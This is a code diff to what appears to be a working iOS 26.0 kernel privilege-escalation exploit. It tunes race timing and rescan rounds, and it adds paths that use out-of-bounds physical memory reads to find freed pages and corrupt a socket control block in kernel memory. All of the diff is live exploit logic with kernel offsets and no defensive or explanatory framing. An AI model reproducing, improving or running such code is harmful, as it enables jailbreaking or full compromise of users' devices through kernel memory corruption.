@@ -86,8 +86,9 @@ kern_return_t mach_vm_deallocate(vm_map_t target, mach_vm_address_t address,
 #define PE_V2_RACE_INNER_BONUS         30
 #define PE_V2_RACE_USLEEP              50
 
-#define PE_V2_TARGETED_RESCAN_ROUNDS   3
-#define PE_V2_TARGETED_RESCAN_DELAY_US 20000
+#define PE_V2_TARGETED_RESCAN_ROUNDS   5
+#define PE_V2_TARGETED_RESCAN_DELAY_US 500000
+#define PE_V2_FINAL_RESCAN_SETTLE_US   1000000
 
 // ===== Kernel struct field offsets — iOS 26.0 (xnu-12377) =====
 // Source: W0lfSword XPF-verified values (2026-08-31)
@@ -1323,7 +1324,49 @@ static bool pe_v2(void) {
                     success = true;
                     break;
                 } else {
+                    if (freedOffsetCount < PE_V2_MAX_FREED_WIRED_PER_MAPPING)
+                        freedOffsets[freedOffsetCount++] = seekingOffset;
+
                     if (socketPortsCount >= maxSocketsCount) {
+                        printf("[i] pe_v2: socket limit, final rescan "
+                               "(%llu freed offsets, 1s settle)\n",
+                               freedOffsetCount);
+                        usleep(PE_V2_FINAL_RESCAN_SETTLE_US);
+
+                        bool finalHit = false;
+                        for (unsigned round = 0;
+                             round < PE_V2_TARGETED_RESCAN_ROUNDS && !finalHit;
+                             round++) {
+                            if (round > 0)
+                                usleep(PE_V2_TARGETED_RESCAN_DELAY_US);
+                            for (uint64_t fo = 0; fo < freedOffsetCount; fo++) {
+                                kr = physical_oob_read_mo(
+                                    memoryObject, freedOffsets[fo],
+                                    OOB_SIZE, OOB_OFFSET, readBuffer);
+                                if (kr != KERN_SUCCESS) continue;
+                                if (*(uint64_t *)readBuffer == wiredPageMarker)
+                                    continue;
+                                if (find_and_corrupt_socket(
+                                        memoryObject, freedOffsets[fo],
+                                        readBuffer, writeBuffer, nil,
+                                        false) == KERN_SUCCESS) {
+                                    printf("[+] pe_v2: final rescan hit at "
+                                           "offset %#llx (round %u)\n",
+                                           freedOffsets[fo], round + 1);
+                                    finalHit = true;
+                                    break;
+                                }
+                            }
+                        }
+                        if (finalHit) {
+                            success = true;
+                            break;
+                        }
+                        printf("[i] pe_v2: final rescan missed "
+                               "(%llu offsets, %u rounds)\n",
+                               freedOffsetCount,
+                               (unsigned)PE_V2_TARGETED_RESCAN_ROUNDS);
+
                         sockets_release_fast();
                         socketPortsCount = 0;
                         if (mappingRecycleCount >= PE_V2_MAX_MAPPING_RECYCLES) {
@@ -1337,44 +1380,17 @@ static bool pe_v2(void) {
                         recycleMapping = true;
                         break;
                     }
-
-                    if (freedOffsetCount < PE_V2_MAX_FREED_WIRED_PER_MAPPING)
-                        freedOffsets[freedOffsetCount++] = seekingOffset;
-
-                    bool rescanHit = false;
-                    for (unsigned round = 0;
-                         round < PE_V2_TARGETED_RESCAN_ROUNDS && !rescanHit;
-                         round++) {
-                        if (round > 0) usleep(PE_V2_TARGETED_RESCAN_DELAY_US);
-                        for (uint64_t fo = 0; fo < freedOffsetCount; fo++) {
-                            kr = physical_oob_read_mo(
-                                memoryObject, freedOffsets[fo],
-                                OOB_SIZE, OOB_OFFSET, readBuffer);
-                            if (kr != KERN_SUCCESS) continue;
-                            if (*(uint64_t *)readBuffer == wiredPageMarker)
-                                continue;
-                            if (find_and_corrupt_socket(
-                                    memoryObject, freedOffsets[fo],
-                                    readBuffer, writeBuffer, nil,
-                                    false) == KERN_SUCCESS) {
-                                printf("[+] pe_v2: targeted rescan hit at "
-                                       "offset %#llx (round %u)\n",
-                                       freedOffsets[fo], round + 1);
-                                rescanHit = true;
-                                break;
-                            }
-                        }
-                    }
-                    if (rescanHit) {
-                        success = true;
-                        break;
-                    }
-                    printf("[i] pe_v2: targeted rescan missed "
-                           "(%llu offsets, %u rounds), continuing\n",
-                           freedOffsetCount,
-                           (unsigned)PE_V2_TARGETED_RESCAN_ROUNDS);
                     seekingOffset += PAGE_SIZE;
                 }
+            }
+            else if (fastSocketPortsCount > 0 &&
+                     find_and_corrupt_socket(memoryObject, seekingOffset,
+                                                readBuffer, writeBuffer, nil,
+                                                false) == KERN_SUCCESS) {
+                printf("[+] pe_v2: offset %#llx: Found PCB in forward scan!\n",
+                       seekingOffset);
+                success = true;
+                break;
             }
             else {
                 seekingOffset += PAGE_SIZE;
